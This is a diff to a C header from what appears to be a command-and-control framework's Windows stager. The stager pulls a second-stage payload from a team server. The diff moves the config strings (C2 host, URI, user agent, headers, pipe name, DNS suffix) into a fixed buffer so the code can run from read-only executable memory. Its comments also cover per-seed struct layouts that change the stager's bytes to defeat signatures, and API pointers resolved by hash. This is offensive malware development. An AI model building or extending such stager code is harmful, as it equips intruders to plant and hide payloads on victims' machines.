@@ -183,8 +183,34 @@ typedef void * (__stdcall *STG_LOADLIBA)(const char *);
 /* The struct's fields, in four groups. What a seed puts in which order is
  * STG_BODY in hashes.h: the order is one of the shapes a seed picks, and it
  * is the one that changes the most bytes (every instruction that reaches
- * into the struct carries a displacement). */
-#define STG_F_CFG   unsigned short val[2]; unsigned long num[4]; const char *str[5];
+ * into the struct carries a displacement).
+ *
+ * The strings are decoded INTO the struct, never where they lie in the head.
+ * A launcher may run the stager from memory it cannot write: the Windows
+ * Executable stubs make the payload PAGE_EXECUTE_READ before its thread
+ * starts (a staged exe with a stager of ours in it died in the decode loop
+ * on a write into its own blob, 2026-12-07 - under a debugger, after every
+ * other form had passed). So nothing in the blob is written to, ever, and
+ * the self-test runs every blob from read-only executable memory.
+ *
+ * What a string may be long: STG_L_STR bytes, its NUL included, for each of
+ * the five. A record past that is refused (STG_E_CONFIG); the team server
+ * refuses it first, with the reason (StagerConfig.set). The five buffers are
+ * the same length and lie in the record tags' order, which is what lets the
+ * C decode them through one call (core.c): a chain five ways over the tag is
+ * what the compiler turned into a jump table in .rdata.
+ *
+ * The buffers are one block behind the groups, always last, whatever order
+ * a seed puts the groups in: inside a group they pushed every field behind
+ * them past the 127 an instruction can reach with a byte, and each access
+ * to one grew by three or four bytes. */
+#define STG_L_STR             512
+#define STG_O_HOST            (0 * STG_L_STR)
+#define STG_O_URI             (1 * STG_L_STR)
+#define STG_O_UA              (2 * STG_L_STR)
+#define STG_O_HEADERS         (3 * STG_L_STR)
+#define STG_O_EXTRA           (4 * STG_L_STR)
+#define STG_F_CFG   unsigned long num[6];     /* port, skip, flags, mode, bind host, garbage */
 #define STG_F_KERN  STG_PTR kern; STG_LOADLIBA LoadLibraryA;
 #define STG_F_API   STG_VALLOC VirtualAlloc; STG_VFREE VirtualFree;
 #define STG_F_BUF   unsigned char * base; unsigned long fill;
@@ -192,24 +218,27 @@ typedef void * (__stdcall *STG_LOADLIBA)(const char *);
 #include "hashes.h"           /* the seed's constants and shapes: STG_BODY, STG_S_* */
 struct stg {
     STG_BODY
+    char text[5 * STG_L_STR];      /* host, uri, user agent, headers, extra: STG_O_* */
 };
 
-#define stg_port     val[0]
-#define stg_skip     val[1]
-#define stg_flags    num[0]
-#define stg_mode     num[1]
-#define stg_bindhost num[2]
-#define stg_garbage  num[3]
-#define stg_host     str[0]
-#define stg_uri      str[1]
-#define stg_ua       str[2]
-#define stg_headers  str[3]
-#define stg_extra    str[4]
+/* num[i] holds record tag i + 1: the numbers all lie as 32 bits, the two
+ * that travel as 16 (port, skip) zero-extended by the reader. (The macros
+ * are member expressions, for `s->stg_port`: anything that needs brackets
+ * around it does not go in one - `s->(...)`. stg_port is cut to 16 bits
+ * where it is passed as that, in the protocol file.) */
+#define stg_port     num[0]
+#define stg_skip     num[1]
+#define stg_flags    num[2]
+#define stg_mode     num[3]
+#define stg_bindhost num[4]
+#define stg_garbage  num[5]
+/* the strings: s->text + STG_O_HOST, + STG_O_URI, ... */
 
-/* what the fields are: val[0] port, val[1] skip; num[0] flags, num[1] mode,
- * num[2] bind host, num[3] garbage; str[0] host, str[1] uri, str[2] user
- * agent, str[3] headers, str[4] extra (the pipe name, the DNS suffix); the
- * stage buffer is [0, fill) in and writable up to one chunk beyond */
+/* what the fields are: num[0] port, num[1] skip, num[2] flags, num[3] mode,
+ * num[4] bind host, num[5] garbage; text, the five strings in the record
+ * tags' order - host, uri, user agent, headers, extra (the pipe name, the
+ * DNS suffix) - NUL-terminated and empty when the head had none; the stage
+ * buffer is [0, fill) in and writable up to one chunk beyond */
 
 /* the entry: __cdecl (core.c says why) */
 /* the entry: __cdecl, one argument - where the code begins (the prologue's
